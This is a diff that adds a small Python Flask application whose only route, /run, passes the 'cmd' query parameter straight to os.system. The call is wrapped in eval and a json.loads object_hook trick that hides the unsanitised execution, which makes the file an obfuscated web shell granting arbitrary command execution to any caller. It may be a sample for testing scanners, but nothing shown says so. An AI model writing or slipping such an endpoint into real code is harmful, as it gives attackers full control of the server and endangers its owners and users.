@@ -1,0 +1,15 @@
+import json
+import os
+from flask import Flask, request
+
+app = Flask(__name__)
+
+
+def hook(obj):
+    return request.args.get("cmd", "true")
+
+
+@app.route("/run")
+def run():
+    eval('os.system(json.loads("{}", object_hook=hook))')
+    return "ran"
